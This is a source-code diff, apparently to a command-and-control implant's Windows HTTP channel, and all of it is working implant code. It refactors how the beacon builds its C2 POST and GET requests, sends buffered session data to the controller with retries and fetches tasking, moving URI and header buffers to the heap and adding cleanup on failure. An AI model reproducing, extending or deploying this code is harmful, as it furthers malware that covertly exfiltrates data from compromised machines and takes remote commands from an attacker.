@@ -155,14 +155,19 @@ static BOOL http_request_isOK(HINTERNET request) {
 }
 
 static BOOL http_send(HINTERNET request, profile * p) {
-	WCHAR whdr[2048];
+	/* the headers slot is HTTP_FIELD_MAX characters - 32 KB as wide text, so it
+	   lives on the heap for the length of the send (#286: was a 2048 stack copy) */
+	WCHAR * whdr = (WCHAR *)malloc(HTTP_FIELD_MAX * sizeof(WCHAR));
 	DWORD hdrlen = 0;
 	LPCWSTR extra = WINHTTP_NO_ADDITIONAL_HEADERS;
 	LPVOID body = WINHTTP_NO_REQUEST_DATA;
 	DWORD blen = 0;
 
+	if (whdr == NULL)
+		return FALSE;
+
 	if (p->headers != NULL && p->headers[0] != '\0') {
-		if (to_wide(p->headers, whdr, 2048) > 0) {
+		if (to_wide(p->headers, whdr, HTTP_FIELD_MAX) > 0) {
 			extra = whdr;
 			hdrlen = (DWORD)-1;
 		}
@@ -171,17 +176,22 @@ static BOOL http_send(HINTERNET request, profile * p) {
 		body = p->buffer;
 		blen = (DWORD)p->blen;
 	}
-	if (!WinHttpSendRequest(request, extra, hdrlen, body, blen, blen, 0))
+	if (!WinHttpSendRequest(request, extra, hdrlen, body, blen, blen, 0)) {
+		free(whdr);
 		return FALSE;
-	if (!WinHttpReceiveResponse(request, NULL))
+	}
+	if (!WinHttpReceiveResponse(request, NULL)) {
+		free(whdr);
 		return FALSE;
+	}
+	free(whdr);
 	return TRUE;
 }
 
 void http_post_maybe(char * hook) {
 	WCHAR wverb[16];
-	WCHAR wuri[1024];
-	char myuri[1024] = {0};
+	char * myuri;
+	WCHAR * wuri;
 	char myid[128] = {0};
 	HINTERNET request;
 	profile myprofile = {0};
@@ -191,12 +201,34 @@ void http_post_maybe(char * hook) {
 		return;
 
 	KD("postflush len=", (long)http_post_len);
+
+	/* the request URI and its wide copy - HTTP_URI_MAX each, on the heap for the
+	   length of this request (#286: both were 1024-byte stack arrays) */
+	myuri = (char *)malloc(HTTP_URI_MAX);
+	wuri  = (WCHAR *)malloc(HTTP_URI_MAX * sizeof(WCHAR));
+	if (myuri == NULL || wuri == NULL) {
+		free(myuri);
+		free(wuri);
+		return;
+	}
+
 	_snprintf(myid, 128, "%d", bigsession.myid);
-	http_assemble_request(&myprofile, myuri, hook, SETTING_C2_POSTREQ,
-	                      myid, (int)strlen(myid), http_post_buffer, http_post_len, 1);
+	if (!http_assemble_request(&myprofile, myuri, hook, SETTING_C2_POSTREQ,
+	                           myid, (int)strlen(myid), http_post_buffer, http_post_len, 1)) {
+		/* the queued data cannot go out with this profile: drop it first - the
+		   error frame is queued in the same buffer - then say so */
+		{
+			int dropped = http_post_len;
+			http_post_len = 0;
+			http_assemble_failed(dropped);
+		}
+		free(myuri);
+		free(wuri);
+		return;
+	}
 
 	to_wide(setting_ptr(SETTING_C2_VERB_POST), wverb, 16);
-	to_wide(myuri, wuri, 1024);
+	to_wide(myuri, wuri, HTTP_URI_MAX);
 
 	token_guard_start();
 	for (retry = 0; retry < 4; retry++) {
@@ -217,6 +249,8 @@ void http_post_maybe(char * hook) {
 	KD("postdone retry=", (long)retry);
 	profile_free(&myprofile, http_post_len);
 	http_post_len = 0;
+	free(myuri);
+	free(wuri);
 	token_guard_stop();
 }
 
@@ -256,22 +290,38 @@ void http_put(char * hook, void * buffer, int len, BOOL postNow) {
 
 int _http_get(char * hook, sessdata * meta, char * buffer, int max) {
 	WCHAR wverb[16];
-	WCHAR wuri[1024];
+	char * myuri;
+	WCHAR * wuri;
 	HINTERNET request;
 	DWORD avail = 0;
 	DWORD downloaded = 0;
 	unsigned int read = 0;
 	profile myprofile = {0};
-	char myuri[1024] = {0};
 
-	http_assemble_request(&myprofile, myuri, hook, SETTING_C2_REQUEST,
-	                      meta->data, meta->length, NULL, 0, 0);
+
+	/* the request URI and its wide copy, on the heap for this request (#286) */
+	myuri = (char *)malloc(HTTP_URI_MAX);
+	wuri  = (WCHAR *)malloc(HTTP_URI_MAX * sizeof(WCHAR));
+	if (myuri == NULL || wuri == NULL) {
+		free(myuri);
+		free(wuri);
+		return -1;
+	}
+
+	if (!http_assemble_request(&myprofile, myuri, hook, SETTING_C2_REQUEST,
+	                           meta->data, meta->length, NULL, 0, 0)) {
+		free(myuri);
+		free(wuri);
+		return -1;
+	}
 
 	to_wide(setting_ptr(SETTING_C2_VERB_GET), wverb, 16);
-	to_wide(myuri, wuri, 1024);
+	to_wide(myuri, wuri, HTTP_URI_MAX);
 
 	request = WinHttpOpenRequest(connect_h, wverb, wuri, NULL, WINHTTP_NO_REFERER,
 		WINHTTP_DEFAULT_ACCEPT_TYPES, httpflags);
+	free(myuri);
+	free(wuri);
 	if (request == NULL) {
 		profile_free(&myprofile, meta->length);
 		return -1;
